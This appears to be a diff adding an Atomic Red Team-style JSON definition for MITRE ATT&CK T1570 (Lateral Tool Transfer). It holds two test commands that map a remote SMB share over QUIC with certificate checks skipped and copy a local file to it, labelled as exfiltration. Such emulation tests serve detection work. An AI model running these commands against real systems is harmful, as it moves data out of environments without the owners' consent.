@@ -1,0 +1,19 @@
+{
+  "ID": "T1570",
+  "Title": "Lateral Tool Transfer",
+  "Description": "Adversaries transfer files or tools between systems within a compromised environment, such as mapping and copying data over SMB-based network shares, to support further exploitation or exfiltration.",
+  "atomic_tests": [
+    {
+      "title": "Exfiltration Over SMB over QUIC (New-SmbMapping)",
+      "auto_generated_guid": "d8d13303-159e-4f33-89f4-9f07812d016f",
+      "description": "Maps a remote SMB share over QUIC using New-SmbMapping and copies a local file to it.",
+      "command": "New-SmbMapping -RemotePath '#{remote_path}' -TransportType QUIC -SkipCertificateCheck\ncopy '#{local_file}' 'Z:\\'\n"
+    },
+    {
+      "title": "Exfiltration Over SMB over QUIC (NET USE)",
+      "auto_generated_guid": "183235ca-8e6c-422c-88c2-3aa28c4825d9",
+      "description": "Maps a remote SMB share over QUIC using NET USE and copies a local file to it.",
+      "command": "NET USE * '#{remote_path}' /TRANSPORT:QUIC /SKIPCERTCHECK\ncopy '#{local_file}' '*:\\'\n"
+    }
+  ]
+}
